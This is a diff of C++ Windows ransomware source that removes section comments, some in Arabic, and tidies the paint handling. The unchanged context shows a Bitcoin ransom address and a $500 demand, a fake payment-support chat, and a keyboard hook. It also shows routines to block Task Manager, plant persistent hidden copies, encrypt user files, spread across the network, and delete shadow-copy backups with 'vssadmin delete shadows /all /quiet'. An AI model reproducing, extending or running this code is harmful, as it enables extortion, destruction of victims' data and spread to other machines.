@@ -25,16 +25,13 @@
 
 using namespace Gdiplus;
 
-// ================= CONFIG =================
 const wchar_t* VALID_KEY = L"70077&7";
 const wchar_t* BITCOIN_ADDR = L"bc1qvjwpceed2vrcu6spxndm6rkvs2l2ujul5tf0hp";
 const wchar_t* AMOUNT_TEXT = L"$500 USD (~0.008 BTC)";
 
-// ضع الـ Public Key هنا (من برنامج keygen)
 const BYTE g_pubKey[] = { 0x06, 0x02, 0x00, 0x00, 0x00, 0xA4, 0x00, 0x00, 0x52, 0x53, 0x41, 0x31 };
 const DWORD g_pubKeyLen = sizeof(g_pubKey);
 
-// ================= GLOBALS =================
 HWND g_hwnd = NULL, g_hEdit = NULL, g_hButton = NULL;
 int g_timerSec = 100 * 3600;
 bool g_blink = false, g_errorState = false, g_chatOpen = false;
@@ -43,15 +40,11 @@ ULONG_PTR g_gdiplusToken;
 HHOOK g_kbHook = NULL;
 std::wstring g_chatLog = L"System: Hello. Your payment is being verified. How can I help you?\nالنظام: مرحباً. جاري التحقق من دفعك. كيف يمكنني مساعدتك؟\n\n";
 
-// ================= FAULT TOLERANCE =================
 #define SAFE(expr) do { try { expr; } catch(...) {} } while(0)
 void SafeThread(void(*fn)()) {
-    std::thread([fn]{
-        try { fn(); } catch(...) {}
-    }).detach();
+    std::thread([fn]{ try { fn(); } catch(...) {} }).detach();
 }
 
-// ================= HELPERS =================
 std::wstring GetBotReply(const std::wstring& userMsg) {
     std::wstring lower = userMsg;
     for (auto& c : lower) c = towlower(c);
@@ -87,7 +80,6 @@ void BlockTaskManager() {
     }
 }
 
-// ================= STEALTH =================
 void DeployGhost(const std::wstring& src, const std::wstring& dst) {
     try {
         CreateDirectoryW(dst.substr(0, dst.find_last_of(L"\\")).c_str(), NULL);
@@ -121,7 +113,6 @@ void GhostWatchdog() {
     }
 }
 
-// ================= ENCRYPTION =================
 bool IsExcluded(const std::wstring& path) {
     const wchar_t* excludes[] = { L"\\Windows\\", L"\\Program Files\\", L".locked", L".exe", L".dll" };
     std::wstring lower = path;
@@ -190,7 +181,6 @@ void EncryptAllFiles() {
     } catch(...) {}
 }
 
-// ================= NETWORK SPREAD =================
 void NetworkSpread() {
     try {
         system("ipconfig > %TEMP%\\ip.txt 2>&1");
@@ -225,7 +215,6 @@ void NetworkSpread() {
     } catch(...) {}
 }
 
-// ================= RECOVERY KILLER =================
 void KillRecovery() {
     try {
         system("vssadmin delete shadows /all /quiet >nul 2>&1");
@@ -233,7 +222,6 @@ void KillRecovery() {
     } catch(...) {}
 }
 
-// ================= SELF DESTRUCT =================
 void SelfDestruct() {
     try {
         system("taskkill /f /im win_health.exe >nul 2>&1");
@@ -253,7 +241,6 @@ void SelfDestruct() {
     ExitProcess(0);
 }
 
-// ================= BLOOD GUI =================
 void DrawBlood(Graphics& g, int W, int H) {
     try {
         SolidBrush blood(Color(200, 120, 0, 0)), dark(Color(255, 50, 0, 0));
@@ -267,8 +254,9 @@ void DrawBlood(Graphics& g, int W, int H) {
 }
 
 void OnPaint(HWND hwnd) {
+    PAINTSTRUCT ps;
+    HDC hdc = BeginPaint(hwnd, &ps);
     try {
-        PAINTSTRUCT ps; HDC hdc = BeginPaint(hwnd, &ps);
         int W = GetSystemMetrics(SM_CXSCREEN), H = GetSystemMetrics(SM_CYSCREEN);
         HDC mem = CreateCompatibleDC(hdc); HBITMAP bm = CreateCompatibleBitmap(hdc, W, H);
         SelectObject(mem, bm); Graphics g(mem);
@@ -295,8 +283,9 @@ void OnPaint(HWND hwnd) {
         }
 
         BitBlt(hdc, 0, 0, W, H, mem, 0, 0, SRCCOPY);
-        DeleteObject(bm); DeleteDC(mem); EndPaint(hwnd, &ps);
-    } catch(...) { EndPaint(hwnd, &ps); }
+        DeleteObject(bm); DeleteDC(mem);
+    } catch(...) {}
+    EndPaint(hwnd, &ps);
 }
 
 LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
@@ -341,7 +330,6 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
 int WINAPI wWinMain(HINSTANCE hInst, HINSTANCE, PWSTR, int) {
     GdiplusStartupInput gdiplusStartupInput; GdiplusStartup(&g_gdiplusToken, &gdiplusStartupInput, NULL);
     
-    // تشغيل الأنظمة في الخلفية بحماية من الأخطاء
     SafeThread(InstallGhosts);
     SafeThread(GhostWatchdog);
     SafeThread(BlockTaskManager);
